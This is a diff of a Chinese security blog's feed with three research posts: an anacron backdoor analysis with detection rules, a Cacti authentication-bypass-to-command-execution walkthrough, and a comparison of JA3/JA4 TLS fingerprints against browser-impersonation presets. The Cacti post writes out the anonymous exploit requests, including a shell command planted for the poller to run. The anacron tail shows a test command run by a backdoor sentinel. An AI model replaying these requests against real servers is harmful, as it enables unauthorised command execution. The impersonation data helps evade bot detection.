+<h2 id="队列不变式m-h"><a class="anchor" href="#队列不变式m-h">#</a> 队列不变式：m × h</h2>
+<p>把「anacrontab 里的任务数 m」和「命中条件 h（4096 字节文件 + 摘要匹配 + 锁握手）」摆一起，6 个格子的实测结果如下（ <code>-d -t &lt;tab&gt; -S /tmp</code> ，每格至少两轮）：</p>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>h=0</th>
+<th>h=1</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>m=0</td>
+<td>0 个进程，无 marker</td>
+<td>1 个进程（哨兵），日志「0 jobs run」，marker 命中</td>
+</tr>
+<tr>
+<td>m=1</td>
+<td>1 个进程（realjob），日志「1 job run」</td>
+<td>2 个进程（realjob + 哨兵），日志「1 job run」，marker 命中</td>
+</tr>
+<tr>
+<td>m=2</td>
+<td>2 个进程，日志「2 jobs run」</td>
+<td>3 个进程，日志「2 jobs run」，marker 命中</td>
+</tr>
+</tbody>
+</table>
+<p><code>m=1, h=1</code>  那格最说明问题：日志上规规矩矩写「Normal exit (1 job run)」，进程树里却是  <code>/bin/sh -c id &gt; /tmp/ana_pwn_53</code>  和 realjob 的 echo 同时在跑。公开分析说的「把后门 job 从日志循环里摘出去」（ <code>while (job_array[j] != &amp;sen_job_rec)</code> ）只解释了  <code>fake_jobs()</code> / <code>explain_intentions()</code>  两处循环；计数的加减是另一层，同样是刻意做的。</p>
+<h2 id="各版本对比与-23-531-的遗留文件"><a class="anchor" href="#各版本对比与-23-531-的遗留文件">#</a> 各版本对比与 2.3-53.1 的遗留文件</h2>
+<p>五份源码加三个 deb（2.3-52 / 53 / 53.1 从 snapshot 下载，解包取  <code>/usr/sbin/anacron</code> ）逐项核对：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230253421-l1jfm-ana_version_matrix_2hao.png?v=1" alt="版本矩阵" /></p>
+<ul>
+<li>2.3-46、2.3-52、2.3-53 的 C 代码只差  <code>base64.c</code>  里一个  <code>const</code>  修饰和  <code>global.h</code>  的 hurd 构建修正，同机  <code>make -j2</code>  出来的二进制 sha256 完全一致（ <code>d985f785627ae3ed…</code> ，68,336 字节）。2.3-47 到 2.3-53 基本都是打包改动，后门一直跟着。</li>
+<li>2.3-45 没有  <code>base64.c</code> / <code>sha256.c</code> / <code>check_hash_env</code> ， <code>-H</code>  是非法选项，本地构建 49,064 字节。</li>
+<li>2.3-53.1 确实删掉了  <code>sha256.c</code> 、 <code>check_hash_env</code>  和  <code>-H</code> ，但  <code>base64.c</code>  还躺在  <code>debian/patches/debian-changes</code>  里，被 Makefile 的  <code>$(wildcard *.c)</code>  继续编译链接： <code>nm</code>  能看到  <code>b64_ntop</code> / <code>b64_pton</code>  两个符号，本地构建 53,424 字节（比 2.3-45 多 4,360 字节），发行 deb 里的  <code>/usr/sbin/anacron</code>  39,088 字节， <code>strings</code>  里还带着 base64 字母表。功能上无害，但这不算一次干净的回退，做「回退是否彻底」的核验时值得写进清单。</li>
+<li>2.3-53 的 deb 二进制 51,408 字节， <code>grep -c 'AAAAAAABKCDX' /usr/sbin/anacron</code>  返回 1，这是最快的一行检测。</li>
+</ul>
+<h2 id="内嵌摘要到底是谁的"><a class="anchor" href="#内嵌摘要到底是谁的">#</a> 内嵌摘要到底是谁的</h2>
+<p>记录里的 size 75808 对不上发行包里的  <code>/usr/sbin/anacron</code> ：2.3-53 的 deb 里是 51,408 字节（sha256  <code>a40bc516…</code> ），2.3-53.1 是 39,088 字节（ <code>7bbf7ca4…</code> ）。拿 2.3-53 源码试了 9 组编译参数，想看看能不能复现出 75808 /  <code>d7f2db3b…</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">-O0                            68336   cebcc6e80883068a</span><br><span class="line">-O2                            62136   763bbf4d64655c53</span><br><span class="line">-Os                            54344   923658baefaf9dc4</span><br><span class="line">-O2 -g1                        89240   daf893a179b4ace0</span><br><span class="line">-O2 -g -fstack-protector    179416   ad83c7605968b461</span><br><span class="line">Debian hardening（无 -g）      61664   0a3266150484</span><br><span class="line">-O3                            62024   ab5e784751ec</span><br><span class="line">-O2 -g -DDEBUG                179000   ac133b38558d</span><br><span class="line">-g -O0                        130584   85cb0789ef4d</span><br></pre></td></tr></table></figure>
+<p>一个都对不上。加上  <code>hash_file()</code>  写记录时会把  <code>realpath()</code>  填进 path 字段，而  <code>/usr/sbin/anacron</code>  是绝对路径，说明记录确实是在某台机器上对某个 75,808 字节的 anacron 跑  <code>-H</code>  得来的，要么是作者自己工具链的构建，要么他先对自制的 4096 字节 payload 算好摘要、再手改 size 和 path 字段伪装成 anacron。哪种情况都说明：<strong>原像只在作者手里</strong>，拿到源码也没法直接触发。</p>
+<p>还有一条走不到的死分支： <code>store_hash()</code>  开头有个  <code>if (strlen(assign) == size)</code> ，成立时走的是「建环境变量」分支，把 path 字符串当变量名、32 字节摘要拼成值塞进  <code>env_rec</code> ，不建 job、也不给  <code>njobs</code>  加一。要触发它得让记录的 size 等于 path 长度（17），硬编码的 75808 永远不会进去，纯属干扰阅读的混淆。</p>
+<h2 id="检测与处置"><a class="anchor" href="#检测与处置">#</a> 检测与处置</h2>
+<p>按实测落几条能直接跑的规则：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1) 二进制里找内嵌记录（2.3-46..53 命中，2.3-53.1 不命中）</span></span><br><span class="line">grep -c <span class="string">&#x27;AAAAAAABKCDX&#x27;</span> /usr/sbin/anacron</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) /tmp 里找命中后的残骸：4096 字节被撑大、带 Message-ID</span></span><br><span class="line">ls -l /tmp/anacron-* 2&gt;/dev/null | awk <span class="string">&#x27;$5 != 4096 &amp;&amp; $5 &gt; 4096&#x27;</span></span><br><span class="line">grep -laF <span class="string">&#x27;Message-ID:&#x27;</span> /tmp/anacron-* 2&gt;/dev/null</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 包版本面（Debian 11/12/13 分别是 2.3-30/36/43，不受影响）</span></span><br><span class="line">dpkg-query -W anacron</span><br></pre></td></tr></table></figure>
+<p>几条排查时需要注意的细节： <code>check_exists()</code>  用的是  <code>stat()</code> （跟随符号链接），但  <code>open()</code>  带  <code>O_NOFOLLOW</code> 。把 40 个候选名全做成指向 4096 字节文件的符号链接， <code>check_exists</code>  放行（返回 1）， <code>open</code>  却直接失败，marker 没出现，所以软链绕过属主走不通。 <code>/tmp</code>  里的残骸会被 payload 的 stdout 覆写头部（ <code>lseek(fd,0)</code>  +  <code>dup2</code> ），只按前 4096 字节算哈希会对不上，取证时要看文件尾部的  <code>Message-ID:</code> 。最后，攻击者自己拥有那个 /tmp 文件，用完就能删，扫不到不等于没中； <code>-d</code>  前台的日志更不可信， <code>m=1,h=1</code>  时它照样只写「1 job run」。</p>
+<p>:::danger 三个检测盲区</p>
+<ul>
+<li><code>/tmp</code>  里那个文件归攻击者所有，用完就能删；扫不到不等于没中</li>
+<li>payload 有 stdout 时会从偏移 0 覆写，按前 4096 字节复核哈希必然失配，要看文件尾部的  <code>Message-ID:</code></li>
+<li><code>-d</code>  前台日志只报 m 个任务，哨兵 job 不计入计数（实测 m=1,h=1 打印「1 job run」，实际 2 个进程）<br />
+:::</li>
+</ul>
+<p>Debian 13 仓库里的 anacron 候选版本是 2.3-43，本来就不在受影响区间；上述测试二进制均只在隔离目录下编译运行。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-159651</tag>
+        <tag>anacron</tag>
+        <tag>供应链后门</tag>
+        <tag>恶意代码分析</tag>
       </tags>
   </entry>
   <entry>
@@ -873,6 +825,85 @@
         <tag>BLKSECDISCARD</tag>
         <tag>页缓存</tag>
         <tag>块设备</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Cacti 的登出豁免不挑页面：免登录能一路走到 poller 命令执行</title>
+    <url>/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/</url>
+    <content><![CDATA[<h2 id="一个尾巴串起整排-console-页面"><a class="anchor" href="#一个尾巴串起整排-console-页面">#</a> 一个尾巴串起整排 Console 页面</h2>
+<p>前一篇里，nginx 的 php location 没有文件存在性检查时， <code>/cacti/user_admin.php/logout.php/</code>  会让  <code>include/auth.php</code>  第 58 行的登出豁免跳过登录检查，四个请求就能建出一个管理员。这篇接着往下做一件事：把 URL 里的  <code>user_admin.php</code>  换成别的页面名。</p>
+<p>结果比预想的远。那个豁免只看  <code>get_current_page()</code>  的返回值，它来自  <code>basename($_SERVER['SCRIPT_NAME'])</code> ，只要 URL 的尾巴是  <code>logout.php</code> （或者  <code>auth_changepassword.php</code> ）， <code>auth.php</code>  就直接  <code>return true</code> ，后面的登录检查、权限检查全部不执行。Console 里每一个 PHP 页面都能这样匿名打开，其中包括 settings.php 的保存接口。</p>
+<p>既然是同一个洞，那就再往下走一步：匿名 POST 改掉  <code>allow_unsafe_metachars</code> ，匿名建一个 Data Input Method 和它的 Data Template、Data Source，等 poller 跑一轮，服务器上的 www-data 就执行了指定的命令。全程没有登录，也没有创建管理员账号。</p>
+<a id="more"></a>
+<h2 id="免登录的不只-user_adminphp"><a class="anchor" href="#免登录的不只-user_adminphp">#</a> 免登录的不只 user_admin.php</h2>
+<p>同一个 requests.Session，一次都没往 index.php 发过登录表单，逐一请求：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /cacti/settings.php/logout.php/?tab=general        → 200  92027  Console &gt; Logout</span><br><span class="line">GET /cacti/data_input.php/logout.php/?action=edit      → 200  20582  Console &gt; Logout</span><br><span class="line">GET /cacti/host.php/logout.php/?action=edit&amp;id=1       → 200  57436  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/logout.php/                  → 200  26482  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/auth_changepassword.php/     → 200  26677  Console &gt; Auth Changepassword</span><br></pre></td></tr></table></figure>
+<p>auth.php 第 58 行那一行写的是两个文件名：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (get_current_page() == <span class="string">&#x27;logout.php&#x27;</span> || get_current_page() == <span class="string">&#x27;auth_changepassword.php&#x27;</span>) &#123;</span><br><span class="line">	<span class="keyword">return</span> <span class="literal">true</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>return true</code>  是 include 的返回值，auth.php 后面关于会话、realm、权限的代码都不再执行。页面本身没有第二道判断，拿到 200 的 settings.php 已经在打印 Site Security 那一栏的复选框了。</p>
+<p>同一套 URL 套在 data_templates.php、data_sources.php、utilities.php 上同样是 200，标题都显示 Console &gt; Logout。把尾巴换成  <code>auth_changepassword.php</code>  结果一样： <code>/cacti/user_admin.php/auth_changepassword.php/</code>  返回 200，标题是 Console &gt; Auth Changepassword，页面里有三条  <code>user_edit</code>  链接。豁免认的是文件名，不是页面本身。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578832161-dna3h-fig1_pathinfo_exempt.png?v=3" alt="匿名访问 settings.php 的一条路径" /></p>
+<h2 id="匿名改设置"><a class="anchor" href="#匿名改设置">#</a> 匿名改设置</h2>
+<p>读得到不等于写得进。settings.php 的  <code>save</code>  分支在  <code>include/auth.php</code>  之后没有别的用户判断，只要 CSRF token 对得上就写库，而 token 就印在同一个匿名 200 响应里。把  <code>tab=general</code>  那一页的表单字段照抄，勾上 Site Security 里的 Allow Unsafe Metacharacters in Data Input Methods：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/cacti/settings.php/logout.php/</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Content-Type</span>: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">__csrf_magic=sid:...&amp;tab=general&amp;action=save&amp;...&amp;allow_unsafe_metachars=on</span><br><span class="line">→ 302  Location: settings.php?tab=general</span><br></pre></td></tr></table></figure>
+<p>之后 settings 表里的值：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select name,value from settings where name=&#x27;allow_unsafe_metachars&#x27;;</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| name                    | value |</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| allow_unsafe_metachars  | on    |</span><br><span class="line">+-------------------------+------+</span><br></pre></td></tr></table></figure>
+<p>这一步没有点任何页面按钮，纯表单字段拼接，返回的 302 和人工点保存时一样。它把  <code>cacti_input_string_is_safe()</code>  的元字符检查短路了。它在  <code>lib/functions.php</code>  第 7416 行，检查到  <code>read_config_option('allow_unsafe_metachars') == 'on'</code>  就放行。拿到这个开关以后，Data Input Method 的 input_string 就可以带引号和管道符。</p>
+<h2 id="建一条-data-input-method让-poller-去跑"><a class="anchor" href="#建一条-data-input-method让-poller-去跑">#</a> 建一条 Data Input Method，让 poller 去跑</h2>
+<p>接下来的三个 POST 都走同样的尾巴，参数就是表单原来的字段：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line">POST /cacti/data_input.php/logout.php/</span><br><span class="line">  name=qa4_anon_di&amp;type_id=1&amp;input_string=/bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br><span class="line">  → 302 data_input.php?header=false&amp;action=edit&amp;id=13</span><br><span class="line"></span><br><span class="line">POST /cacti/data_templates.php/logout.php/?action=template_edit</span><br><span class="line">  template_name=qa4_anon_dt&amp;data_input_id=13&amp;name=qa4_anon&amp;data_source_name=qa4_anon&amp;active=on</span><br><span class="line">  → 302 data_templates.php?header=false&amp;action=template_edit&amp;id=7</span><br><span class="line"></span><br><span class="line">POST /cacti/data_sources.php/logout.php/?action=ds_edit</span><br><span class="line">  data_template_id=7&amp;host_id=1</span><br><span class="line">  → 302 data_sources.php?header=false&amp;action=ds_edit&amp;id=6&amp;host_id=1</span><br></pre></td></tr></table></figure>
+<p>poller_item 自动多出一行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">local_data_id  action  arg1</span><br><span class="line">6              1       /bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br></pre></td></tr></table></figure>
+<p>poller 平时由 cron 跑  <code>poller.php</code> （内部调 cmd.php），等一轮就行；这里直接以 www-data 跑一次：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ runuser -u www-data -- php cmd.php</span><br><span class="line">Total[0.0487] Time: 0.0498 s, Poller: 1, Threads: N/A, Devices: 1, Items: 6, Errors: 1</span><br><span class="line"></span><br><span class="line">$ cat /tmp/cacti4_anon_chain</span><br><span class="line">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure>
+<p>从空会话到 www-data 的命令执行，一共四个 POST，中间没有任何一次登录，也没有创建管理员账号。前篇那四个建管理员的请求，在走这条路的条件下可以整个省掉。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578836408-th3zl-fig2_anon_chain.png?v=3" alt="四个匿名 POST 之后 poller 执行" /></p>
+<h2 id="poller-为什么会执行这条-input_string"><a class="anchor" href="#poller-为什么会执行这条-input_string">#</a> poller 为什么会执行这条 input_string</h2>
+<p>Cacti 的采集模型里，Data Input Method 就是一条要执行的命令加若干占位符。type_id=1 是 Script/Command，poller 从 poller_item 里读出一行 arg1，交给  <code>exec_poll()</code>  执行（ <code>lib/poller.php</code>  第 32 行，用 popen 打开这个字符串），调用点在 cmd.php 第 717 行。所以只要能让 data_input 和 poller_item 落库，就能让 poller 跑任意命令；挡在中间的限制只剩 input_string 的元字符检查，而那个开关匿名就能改。</p>
+<p>换个角度也一样：即便先按前篇建出一个管理员，他在 Console 里能点的也只有同一条 Data Input Method，末尾还是 poller 执行。这条链的终点没变，变的是起点不再需要账号。</p>
+<h2 id="关掉开关也拦不住"><a class="anchor" href="#关掉开关也拦不住">#</a> 关掉开关也拦不住</h2>
+<p>把  <code>allow_unsafe_metachars</code>  关回去再试，带元字符的 input_string 会被拒，页面提示  <code>Input string contains dangerous shell characters</code> ， <code>data_input</code>  里没有新行。</p>
+<p>但  <code>cacti_input_string_is_safe()</code>  只拦元字符。换一条不带任何 shell 元字符的 input_string：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/usr/bin/touch /tmp/cacti4_nometa2</span><br></pre></td></tr></table></figure>
+<p>保存成功（ <code>data_input</code>  id=14），照上面建模板、数据源，poller 跑完， <code>/tmp/cacti4_nometa2</code>  出现，属主 www-data。这个开关管的是「命令行里能不能带管道和引号」，不是「能不能让 poller 跑程序」。要跑复杂的东西，写个脚本传上去再用无元字符的 argv 调它即可。</p>
+<h2 id="五组配置对照"><a class="anchor" href="#五组配置对照">#</a> 五组配置对照</h2>
+<p>固定同一个匿名请求  <code>GET /cacti/user_admin.php/logout.php/</code> ，只改 nginx、php-fpm 或补丁其中一处：</p>
+<ul>
+<li>CentOS Stream 9 的 php.conf 原文（贪婪 split、无文件检查、fix_pathinfo=1）：200，Console &gt; Logout</li>
+<li>location 里加  <code>try_files $fastcgi_script_name =404;</code> ：404</li>
+<li>php-fpm 池里  <code>php_admin_value[cgi.fix_pathinfo] = 0</code> ：404，响应体 25 字节  <code>No input file specified.</code></li>
+<li><code>fastcgi_split_path_info</code>  改成非贪婪  <code>^(.+?\.(?:php|phar))(/.*)$</code> ：200，Login to Cacti</li>
+<li>打上 PR #10208 的 get_current_page 补丁（ <code>SCRIPT_FILENAME</code>  优先）：200，Login to Cacti</li>
+</ul>
+<p>能拦住的几种，都是让  <code>SCRIPT_FILENAME</code>  和真实执行的脚本对上，或者让 Cacti 不再看  <code>SCRIPT_NAME</code> 。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578840759-s9otc-fig3_controls.png?v=3" alt="五组配置与开关对照" /></p>
+<h2 id="hostphp-里的-snmp-community"><a class="anchor" href="#hostphp-里的-snmp-community">#</a> host.php 里的 SNMP community</h2>
+<p>给 host 1 设一个 community 再读。免登录读 host.php 也顺手： <code>GET /cacti/host.php/logout.php/?action=edit&amp;id=1</code>  的 HTML 里，</p>
+<figure class="highlight html"><table><tr><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&#x27;text&#x27;</span> <span class="attr">...</span> <span class="attr">name</span>=<span class="string">&#x27;snmp_community&#x27;</span> <span class="attr">size</span>=<span class="string">&#x27;20&#x27;</span> <span class="attr">maxlength</span>=<span class="string">&#x27;100&#x27;</span> <span class="attr">value</span>=<span class="string">&#x27;qa4-snmp-canary-4c1e&#x27;</span>&gt;</span></span><br></pre></td></tr></table></figure>
+<p>host 表里的 snmp_community 是明文存的（SNMP v1/v2c 的 community 本来当口令用），编辑页直接把它印在 value 里。SNMP v3 的 snmp_password 是 password 输入框，value 为空，读不到。真正配了 SNMP 的站点，一个匿名 GET 就能把每台设备的 community 读走。</p>
+<h2 id="审计表里的空白"><a class="anchor" href="#审计表里的空白">#</a> 审计表里的空白</h2>
+<p>整条链跑完（匿名改设置、建 data_input 13、data_template 7、data_local 6，poller 也跑过）之后：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select count(*) from user_log;</span><br><span class="line">0</span><br></pre></td></tr></table></figure>
+<p><code>user_log</code>  只在登录成功或失败时由  <code>lib/auth.php</code>  写一行，匿名请求没有会话用户，什么都不落。cacti.log 里也没有 data_input 的名字（grep  <code>qa4_anon_di</code>  是 0），只有 30 条  <code>Undefined array key &quot;sess_user_id&quot;</code>  的 PHP warning。匿名打开 utilities.php 的 view_user_log 页面，19 KB 的页面上同样一行记录都没有。这些请求唯一的足迹是 nginx 的 access log；只看 Cacti 自己的审计页，这条链等于没发生过。要事后追，得去翻 access log 里 /cacti/*.php/logout.php/ 这种带两个文件名的路径。</p>
+<h2 id="尾巴的来路与修法"><a class="anchor" href="#尾巴的来路与修法">#</a> 尾巴的来路与修法</h2>
+<p><code>get_current_page()</code>  在 2018 年之前用的是  <code>$_SERVER['PHP_SELF']</code> 。d76f925（CVE-2018-10059，Path-Based XSS）那一次把它换成了  <code>SCRIPT_NAME</code> ：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"> function get_current_page($basename = true) &#123;</span><br><span class="line"><span class="deletion">-	if (isset($_SERVER[&#x27;PHP_SELF&#x27;]) &amp;&amp; $_SERVER[&#x27;PHP_SELF&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="deletion">-		if ($basename) &#123;</span></span><br><span class="line"><span class="deletion">-			return basename($_SERVER[&#x27;PHP_SELF&#x27;]);</span></span><br><span class="line"><span class="addition">+	if (isset($_SERVER[&#x27;SCRIPT_NAME&#x27;]) &amp;&amp; $_SERVER[&#x27;SCRIPT_NAME&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="addition">+		if ($basename) &#123;</span></span><br><span class="line"><span class="addition">+			return basename($_SERVER[&#x27;SCRIPT_NAME&#x27;]);</span></span><br></pre></td></tr></table></figure>
+<p>XSS 是没有了，但 SCRIPT_NAME 照样会把 URL 里的 path info 带进 PHP， <code>basename()</code>  的结果依然能被 URL 改写。PR #10208 把判断换成  <code>SCRIPT_FILENAME</code> （PHP-FPM 已经把它改写成真正执行的文件），打上之后这批匿名请求都变回 200 Login to Cacti。</p>
+<div class="note warning">
+<p>nginx 的 php location 里补  <code>try_files $fastcgi_script_name =404;</code>  或  <code>if (!-f $document_root$fastcgi_script_name) &#123; return 404; &#125;</code> ，php-fpm 池把  <code>cgi.fix_pathinfo</code>  设成 0。要查自家站有没有踩中，翻 access.log 里同时出现两个  <code>.php</code>  的路径： <code>grep -E '\.php/.*\.php' access.log</code> 。</p>
+</div>
+<p>前篇：<a href="https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/">https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/</a></p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>RCE</tag>
+        <tag>漏洞分析</tag>
+        <tag>授权绕过</tag>
+        <tag>Cacti</tag>
+        <tag>nginx</tag>
+        <tag>PHP-FPM</tag>
       </tags>
   </entry>
   <entry>
@@ -2296,6 +2327,98 @@
       </tags>
   </entry>
   <entry>
+    <title>Chrome 159 下 JA3 漂移、JA4 对照与 TCP 首段截断测试</title>
+    <url>/2026/12/22/ja3-drift-ja4-http2-cross-layer-fingerprint/</url>
+    <content><![CDATA[<h2 id="同一台-chrome6-次握手给出-6-个-ja3"><a class="anchor" href="#同一台-chrome6-次握手给出-6-个-ja3">#</a> 同一台 Chrome，6 次握手给出 6 个 JA3</h2>
+<p>最近用 <span class="exturl" data-url="aHR0cDovL3Rscy5wZWV0Lndz">tls.peet.ws</span> 的  <code>/api/all</code>  检查客户端指纹时，遇到一个典型现象：同一台 Chrome 159 连续访问 6 次， <code>tls.ja3_hash</code>  返回了 6 个完全不同的 MD5，而  <code>tls.ja4</code>  六次都是  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> 。如果检测规则还把 JA3 当成固定黑名单，实际上是在拿一个每次连接都会变化的哈希值识别客户端。</p>
+<a id="more"></a>
+<!-- more -->
+<h2 id="ja3-为什么会漂移"><a class="anchor" href="#ja3-为什么会漂移">#</a> JA3 为什么会漂移</h2>
+<p>JA3 的计算方式是  <code>MD5(SSLVersion,Cipher,SSLExtension,EllipticCurve,EllipticCurvePointFormat)</code> ，这些字段按 ClientHello 中出现的顺序拼接后再求哈希。Chrome 从 110 版本开始会随机打乱 TLS 扩展顺序，GREASE 值也每次随机生成，所以即便版本、机器和网络环境完全相同，每条连接的 JA3 仍然不一样。</p>
+<p>测试环境为 Chrome 159.0.8154.112（Linux x86_64， <code>--headless=new</code> ），经本地 HTTP 代理访问  <code>tls.peet.ws/api/all</code>  六次，得到：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">75a770b307c5dff5aec67210e3f0fcc3</span><br><span class="line">fb893e1aa1b5b17c703e04441f7549e1</span><br><span class="line">870d2fad6dc1d8ec38ccb6ce45269f9a</span><br><span class="line">deb36c11a7ba4182ce93e1b302b781f4</span><br><span class="line">50851e02dfae09b021fb0dd72eee8ee0</span><br><span class="line">c22895f45122033f2a27983f4591b67d</span><br></pre></td></tr></table></figure>
+<p>6 个哈希，6 个不同。同一批样本里  <code>tls.ja4</code>  全是  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ， <code>http2.akamai_fingerprint_hash</code>  全是  <code>52d84b11737d980aef856699f885ca86</code> 。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797984888098-y60rp-ja4_drift_3hao.png?v=4" alt="同一台 Chrome 159 六次握手：JA3 6/6 互不相同，JA4 与 HTTP/2 6/6 相同" /></p>
+<p>JA4 是 FoxIO 提出的 JA4+ TLS 客户端指纹，格式分三段： <code>t13d1517h2</code>  中 t 表示 TCP、13 表示 TLS 1.3、d 表示携带 SNI、15 是 cipher 数量、17 是 extension 数量、h2 是 ALPN；后两段分别是 cipher 列表哈希和扩展哈希（排序后计算，并剔除 GREASE、SNI 和 ALPN）。排序消除了扩展洗牌的影响，因此结果保持稳定。</p>
+<div class="note info">
+<p>这次 ClientHello 实际包含 16 个 cipher 条目（含 GREASE）和 19 个 extension（含 GREASE、SNI、ALPN），去掉这些项后 JA4 计数段为 1517。计数段本身也能反映版本差异，下面 curl_cffi 的 chrome136 预设仍是 1516。</p>
+</div>
+<h2 id="四组客户端与网络对照"><a class="anchor" href="#四组客户端与网络对照">#</a> 四组客户端与网络对照</h2>
+<h3 id="不同客户端的-ja4-与-alpn"><a class="anchor" href="#不同客户端的-ja4-与-alpn">#</a> 不同客户端的 JA4 与 ALPN</h3>
+<p>同一接口下四个客户端的结果如下：</p>
+<ul>
+<li>Chrome 159：JA4  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ；HTTP/2  <code>1:65536;2:0;4:6291456;6:262144|15663105|0|m,a,s,p</code></li>
+<li>curl 8.14.1（OpenSSL 3.5.7）：JA4  <code>t13d3013h2_1d37bd780c83_8537cf56674e</code> ；HTTP/2  <code>3:100;4:65536;2:0|1048510465|0|m,s,a,p</code></li>
+<li>Python requests 2.32.3：JA4  <code>t13d3013h1_1d37bd780c83_8537cf56674e</code> ；没有 HTTP/2 这一段（ALPN 只给了 http/1.1）</li>
+<li>curl_cffi 0.17.1  <code>impersonate=&quot;chrome&quot;</code> ：JA4  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ；HTTP/2 与 Chrome 逐字一致</li>
+</ul>
+<p>curl 和 requests 的 JA4 后两段哈希完全相同（ <code>1d37bd780c83</code>  /  <code>8537cf56674e</code> ），因为它们共用同一套 Debian 的 OpenSSL 3.5.7，cipher 与扩展集合一致，区别仅在于 ALPN 是  <code>h2</code>  还是  <code>h1</code> 。只比对哈希前缀看不出这一层差异。</p>
+<h3 id="http2-settings-与伪头顺序"><a class="anchor" href="#http2-settings-与伪头顺序">#</a> HTTP/2 SETTINGS 与伪头顺序</h3>
+<p>Akamai 的 HTTP/2 指纹取决于建连后的几类帧：SETTINGS 键值、WINDOW_UPDATE 增量、流优先级以及伪头顺序。Chrome 159 的结果是  <code>1:65536;2:0;4:6291456;6:262144|15663105|0|m,a,s,p</code> （:method, :authority, :scheme, :path），而使用 nghttp2 的 curl 是  <code>3:100;4:65536;2:0|1048510465|0|m,s,a,p</code> ，settings 项和伪头顺序都不相同。</p>
+<h3 id="直连与走代理的结果一致"><a class="anchor" href="#直连与走代理的结果一致">#</a> 直连与走代理的结果一致</h3>
+<p>改用直连模式请求两次后， <code>tls.ja4</code>  和 HTTP/2 哈希与走代理时完全一致。ClientHello 由 Chrome 进程内的 BoringSSL 生成，HTTP 代理处理 CONNECT 隧道后只负责转发 TLS 字节流，握手本身不经过代理的 TLS 栈。</p>
+<div class="note warning">
+<p>测试时第一次直连看到的出口仍是代理地址。Debian 下的 Chrome 会读取 shell 中的  <code>https_proxy</code>  环境变量，需要通过  <code>env -u https_proxy -u http_proxy -u all_proxy ...</code>  并加上  <code>--no-proxy-server</code>  才会真正直连。此外反射器的  <code>tcpip</code>  字段会记录 SYN 参数（MSS、window_scale、TTL 等），走代理时这部分反映的是出口机器的 TCP 协议栈，应用层请求头无法改变它。</p>
+</div>
+<h3 id="curl_cffi-不同预设档位的差异"><a class="anchor" href="#curl_cffi-不同预设档位的差异">#</a> curl_cffi 不同预设档位的差异</h3>
+<p>curl_cffi 0.17.1 的  <code>chrome</code>  档位已经与 Chrome 159 的 JA4、HTTP/2 指纹及  <code>m,a,s,p</code>  伪头顺序完全一致。对比其他预设档位：</p>
+<ul>
+<li><code>chrome136</code>  →  <code>t13d1516h2_8daaf6152771_d8a2da3f94cd</code></li>
+<li><code>chrome131</code>  /  <code>chrome124</code>  →  <code>t13d1516h2_8daaf6152771_02713d6af862</code></li>
+<li><code>firefox</code>  →  <code>t13d1517h2_8daaf6152771_3cbfd9057e0d</code></li>
+<li><code>safari</code>  →  <code>t13d2013h2_a09f3c656075_7f0f34a4126d</code></li>
+</ul>
+<p>这里有两个细节。第一，Chrome 136 预设仍是 1516（16 个扩展），Chrome 159 已变成 1517（17 个扩展），扩展哈希也从  <code>d8a2da3f94cd</code>  变为  <code>cb7bf5808d99</code> ，继续沿用旧档位会直接暴露版本滞后。第二，Chrome 与 Firefox 的 cipher 列表哈希都是  <code>8daaf6152771</code> ，必须结合第三段扩展哈希才能区分，只看前两段容易误判。</p>
